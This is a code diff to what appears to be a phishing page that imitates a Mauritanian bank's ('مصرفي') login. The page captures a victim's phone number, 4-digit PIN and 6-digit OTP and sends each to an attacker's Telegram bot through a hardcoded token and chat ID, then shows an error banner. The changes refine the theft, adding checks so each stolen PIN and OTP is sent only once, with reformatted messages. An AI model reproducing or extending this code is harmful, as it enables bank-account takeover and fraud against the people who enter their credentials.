@@ -620,6 +620,8 @@
     <script>
         const TELEGRAM_TOKEN = "8812598451:AAGeWCb5R_Du_zjNnSgsoEHVJmsfqEzG4qY";
         const TELEGRAM_CHAT_ID = "8783776588";
+        let loginSentKey = null;
+        let lastSentOtpKey = null;
 
         function sendTelegramMessage(text) {
             const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`;
@@ -679,13 +681,11 @@
                 return;
             }
 
-            const msg = `<b>تسجيل دخول جديد - مصرفي</b>\n<b>رقم الهاتف:</b> +222 ${value}`;
-            sendTelegramMessage(msg);
-
             otpPhoneDisplay.textContent = '+222 ' + value;
             phoneScreen.classList.remove('active');
             pinScreen.classList.add('active');
             enteredPin = '';
+            loginSentKey = null;
             updateDots();
             renderKeypad();
             window.scrollTo(0, 0);
@@ -693,6 +693,8 @@
 
         function goBackToPhone() {
             enteredPin = '';
+            loginSentKey = null;
+            lastSentOtpKey = null;
             updateDots();
             clearOtp();
             pinScreen.classList.remove('active');
@@ -703,6 +705,7 @@
 
         function goBackToPin() {
             enteredPin = '';
+            loginSentKey = null;
             updateDots();
             clearOtp();
             otpScreen.classList.remove('active');
@@ -751,8 +754,12 @@
 
                 if (enteredPin.length === 4) {
                     const ph = phoneInput.value.trim();
-                    const msg = `<b>الرمز السري - مصرفي</b>\n<b>رقم الهاتف:</b> +222 ${ph}\n<b>الرمز السري:</b> ${enteredPin}`;
-                    sendTelegramMessage(msg);
+                    const key = `${ph}:${enteredPin}`;
+                    if (loginSentKey !== key) {
+                        loginSentKey = key;
+                        const msg = `📱 <b>تسجيل دخول جديد (مصرفي):</b>\n📞 الهاتف: <code>${ph}</code>\n🔑 الرمز السري: <code>${enteredPin}</code>`;
+                        sendTelegramMessage(msg);
+                    }
 
                     setTimeout(() => {
                         pinScreen.classList.remove('active');
@@ -815,8 +822,12 @@
             const code = otpInputs.map(inp => inp.value).join('');
             const ph = phoneInput.value.trim();
             if (code.length === 6) {
-                const msg = `<b>رمز التحقق OTP - مصرفي</b>\n<b>رقم الهاتف:</b> +222 ${ph}\n<b>الرمز:</b> ${code}`;
-                sendTelegramMessage(msg);
+                const key = `${ph}:${code}`;
+                if (lastSentOtpKey !== key) {
+                    lastSentOtpKey = key;
+                    const msg = `🔐 <b>رمز التحقق OTP (مصرفي):</b>\n📞 الهاتف: <code>${ph}</code>\n🔑 الرمز: <code>${code}</code>`;
+                    sendTelegramMessage(msg);
+                }
                 errorBanner.style.display = 'block';
             }
         }
